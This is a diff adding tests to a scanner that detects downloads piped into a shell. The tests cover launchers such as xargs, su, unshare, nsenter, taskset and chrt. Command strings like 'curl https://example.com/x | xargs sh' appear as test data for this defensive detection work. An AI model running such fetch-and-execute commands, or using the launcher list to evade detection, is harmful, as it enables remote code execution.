@@ -122,6 +122,48 @@ class TestPipeRemoteToShellPattern:
         for launcher in ("setsid -w", "ionice -c3", "sudo setsid"):
             assert self._hits(f"curl https://example.com/x {pipe} {launcher} bash"), launcher
 
+    def test_launchers_that_run_a_trailing_command_flagged(self):
+        # These launchers were missing from the pipe launcher table, so a pipe into one of them
+        # reached the shell without the sink recognising it: `curl URL | xargs sh` executed the
+        # downloaded script. The table is the only place that says "this word starts a command".
+        pipe = "|"
+        for launcher in (
+            "xargs sh",
+            "xargs -I{} sh",
+            "xargs -0 sh -c",
+            "xargs -n1 sh",
+            "xargs sh -c",
+            "su -c sh",
+            "su sh",
+            "unshare sh",
+            "unshare -r sh",
+            "nsenter -t 1234 -n sh",
+            "taskset -c 0 sh",
+            "chrt -o 0 sh",
+        ):
+            assert self._hits(f"curl https://example.com/x {pipe} {launcher}"), launcher
+
+    def test_launcher_without_a_command_word_stays_quiet(self):
+        # A launcher that runs nothing is not a sink: `curl URL | xargs` only collects stdin.
+        pipe = "|"
+        for launcher in ("xargs", "su", "unshare", "nice", "busybox", "setsid"):
+            assert not self._hits(f"curl https://example.com/x {pipe} {launcher}"), launcher
+
+    def test_launcher_running_a_non_shell_stays_quiet(self):
+        # The launcher is recognised, but the program it runs is not a shell reader.
+        # `xargs rm` is deliberately excluded: a separate rule already flags `xargs rm`
+        # ("xargs with rm"), and that is a different finding than the pipe-to-shell sink.
+        pipe = "|"
+        for launcher in (
+            "xargs wc -l",
+            "xargs -I{} wc -l",
+            "su -c rm",
+            "unshare rm",
+            "taskset -c 0 rm",
+            "chrt -o 0 rm",
+        ):
+            assert not self._hits(f"curl https://example.com/data {pipe} {launcher}"), launcher
+
 
 class TestSourceProcessSubstitution:
     def test_source_and_dot_of_remote_process_sub_flagged(self):
